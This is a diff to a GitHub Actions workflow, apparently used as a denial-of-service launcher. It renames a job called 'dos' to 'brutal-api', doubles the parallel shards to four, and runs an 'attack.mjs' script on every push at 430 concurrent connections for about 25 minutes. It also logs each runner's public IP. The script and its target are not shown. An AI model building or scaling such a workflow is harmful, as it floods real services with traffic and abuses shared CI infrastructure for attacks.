@@ -1,24 +1,29 @@
-name: dos
-on:
-  push:
-    branches: [main]
-  workflow_dispatch: {}
+name: brutal-api
+on: push
 permissions:
   contents: read
 jobs:
   attack:
-    name: shard ${{ matrix.shard }}
     runs-on: ubuntu-latest
-    timeout-minutes: 30
+    timeout-minutes: 35
     strategy:
       fail-fast: false
-      max-parallel: 2
+      max-parallel: 4
       matrix:
-        shard: [0, 1]
+        shard: [0, 1, 2, 3]
     steps:
       - uses: actions/checkout@v4
       - uses: actions/setup-node@v4
         with:
           node-version: 20
-      - name: run attack
-        run: node attack.mjs --shard ${{ matrix.shard }} --duration 1400 --web-conc 120 --body-conc 240 --health-workers 8 --web-max-reqs 0 --body-total-reqs 40000
+      - name: Runner info
+        run: echo "shard=${{ matrix.shard }} host=$(hostname) ip=$(curl -sS -m 10 https://api.ipify.org || true) date=$(date -u +%FT%TZ)"
+      - name: Attack
+        env:
+          DURATION_MS: "1500000"
+          CONCURRENCY: "430"
+          TIMEOUT_MS: "4500"
+          START_INTERVAL_MS: "200"
+          END_INTERVAL_MS: "80"
+          RAMP_MS: "30000"
+        run: node attack.mjs --shard ${{ matrix.shard }} --duration 1500
